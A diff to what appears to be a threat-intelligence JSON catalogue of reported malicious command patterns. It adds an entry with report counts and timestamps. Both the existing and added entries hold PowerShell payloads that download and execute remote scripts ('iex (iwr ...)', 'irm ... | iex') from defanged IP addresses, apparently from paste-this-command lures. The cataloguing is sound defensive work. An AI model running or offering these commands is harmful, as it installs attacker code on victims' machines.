@@ -1411,5 +1411,18 @@
     "PayloadExamples": [
       "powershell -w hidden -ep bypass -c $url='http://192[.]168[.]91[.]130/payload/win22.txt'; iex (iwr $url -UseBasicParsing).Content"
     ]
+  },
+  {
+    "Pattern": "powershell.exe -Command \"irm <URL> | iex\" powershell.exe -Command \"irm <URL> | iex\" Ctrl + V...",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-14T01:01:52.549000+00:00",
+    "LastSeen": "2026-12-14T01:01:52.549000+00:00",
+    "ReportIds": [
+      "cmxmkhy4a050l0oml1dkzew12"
+    ],
+    "PayloadExamples": [
+      "powershell.exe -Command \"irm https://168[.]100[.]11[.]253:8443/api/1/download.ps1 | iex\" powershell.exe -Command \"irm https://168[.]100[.]11[.]253:8443/api/1/download.ps1 | iex\" Ctrl + V..."
+    ]
   }
 ]
